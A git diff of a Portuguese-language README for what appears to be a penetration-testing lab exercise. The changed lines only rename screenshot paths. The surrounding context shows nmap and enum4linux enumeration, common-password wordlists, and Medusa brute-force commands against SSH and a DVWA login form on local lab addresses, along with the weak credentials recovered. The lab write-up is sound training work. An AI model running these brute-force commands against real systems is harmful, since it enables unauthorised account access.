@@ -66,7 +66,7 @@ ping 192.168.56.101 -c 4
 
 4 pacotes enviados, 0% de perda — alvo acessível.
 
-![Teste de conectividade](images/01-teste-conectividade-ping.png)
+![Teste de conectividade](images/images/img-01-connective.png)
 
 ### 2. Enumeração de serviços
 
@@ -78,7 +78,7 @@ nmap -sV 192.168.56.101
 
 Resultado: porta `22/tcp` aberta, serviço `OpenSSH 10.2p1 (Ubuntu Linux)`.
 
-![Enumeração de portas com Nmap](images/02-nmap-enumeracao-portas-ssh.png)
+![Enumeração de portas com Nmap](images/img-02-port-end-service-open.png)
 
 **Alvo Web (`.102`)** — enumeração de serviços e informações com enum4linux, salvando a saída em arquivo:
 
@@ -86,7 +86,7 @@ Resultado: porta `22/tcp` aberta, serviço `OpenSSH 10.2p1 (Ubuntu Linux)`.
 enum4linux -a 192.168.56.102 | tee enum4_output.txt
 ```
 
-![Enumeração com enum4linux](images/03-enum4linux-alvo-web.png)
+![Enumeração com enum4linux](images/listing-services-and-information.png)
 
 Com os serviços abertos identificados, foi possível direcionar o ataque de força bruta.
 
@@ -103,7 +103,7 @@ echo -e "root\nubuntu\nadmin\nuser\ntest\ndev\nguest\npostgres\nmysql\nsupport\n
 echo -e "123456\npassword\n12345678\nqwerty\n123456789\n12345\nadmin\nroot\nubuntu\npassw0rd\nletmein\nwelcome\n123123\nabc123" > pass_project.txt
 ```
 
-![Criação das wordlists para SSH](images/04-criacao-wordlist-ssh.png)
+![Criação das wordlists para SSH](images/img-03-create-wordlist.png)
 
 Arquivos correspondentes disponíveis em [`wordlists/users_project.txt`](wordlists/users_project.txt) e [`wordlists/pass_project.txt`](wordlists/pass_project.txt).
 
@@ -114,7 +114,7 @@ echo -e "user\nmsfadmin\nservice" > smb_users.txt && \
 echo -e "password\n123456\npassword\nWelcome123\nmsfadmin" > pass_spray.txt
 ```
 
-![Criação de wordlist de spray](images/09-criacao-wordlist-smb-spray.png)
+![Criação de wordlist de spray](images/img-WEB-create-wordlist.png)
 
 Arquivos em [`wordlists/smb_users.txt`](wordlists/smb_users.txt) e [`wordlists/pass_spray.txt`](wordlists/pass_spray.txt).
 
@@ -126,7 +126,7 @@ Com o host, as wordlists, o protocolo de conexão (`ssh`) e o número de threads
 medusa -h 192.168.56.101 -U users_project.txt -P pass_project.txt -M ssh -t 2
 ```
 
-![Comando Medusa contra SSH](images/05-comando-medusa-ssh.png)
+![Comando Medusa contra SSH](images/img-04-command-medusa.png)
 
 **Resultado:** o Medusa testou as combinações de usuário/senha e encontrou uma credencial válida:
 
@@ -136,17 +136,17 @@ ACCOUNT FOUND: [ssh] Host: 192.168.56.101 User: guest Password: 123456 [SUCCESS]
 
 Durante a execução, o serviço também apresentou instabilidade com o número de threads configurado (mensagens `NOTICE: Login thread prematurely ended`), o que fez o Medusa reduzir automaticamente a quantidade de conexões simultâneas e reenfileirar algumas credenciais para nova tentativa.
 
-![Resultado do ataque SSH](images/06-resultado-medusa-ssh.png)
+![Resultado do ataque SSH](images/Results.png)
 
 ### 5. Ataque de força bruta via Web (DVWA)
 
 Para o alvo web, o primeiro passo foi identificar, pelas ferramentas de desenvolvedor do navegador, a estrutura da requisição de login do DVWA (`POST /dvwa/login.php`), observando os campos do formulário enviados (`username`, `password`, `Login`):
 
-![Identificando a requisição de login](images/07-dvwa-identificando-requisicao-login.png)
+![Identificando a requisição de login](images/img-Web-identifying-request.png)
 
 Em seguida, foi identificada a resposta exibida pela aplicação em caso de falha de autenticação — a mensagem **"Login failed"** — usada como critério (`FAIL`) para o Medusa reconhecer tentativas malsucedidas:
 
-![Identificando a resposta de falha](images/08-dvwa-resposta-login-failed.png)
+![Identificando a resposta de falha](images/img-Web-identifying-response.png)
 
 Com a requisição e a condição de falha mapeadas, o comando do Medusa foi montado utilizando o módulo `http`:
 
@@ -157,11 +157,11 @@ medusa -h 192.168.56.102 -U users.txt -P pass.txt -M http \
   -m 'FAIL=Login failed' -t 6
 ```
 
-![Comando Medusa contra o DVWA](images/10-comando-medusa-http-dvwa.png)
+![Comando Medusa contra o DVWA](images/img-Web-applying-concepts-and-captured-information-to-perform-a-barute-force-attack..png)
 
 **Resultado:** o Medusa reportou diversas combinações de usuário/senha como válidas, entre elas `msfadmin:password`, `admin:123456`, `root:123456`, `msfadmin:123456`, `user:qwerty`, `user:msfadmin`, `user:password` e `user:123456`.
 
-![Resultado do ataque ao DVWA](images/11-resultado-medusa-http-dvwa.png)
+![Resultado do ataque ao DVWA](images/Results-web.png)
 
 ## Observações e aprendizados
 
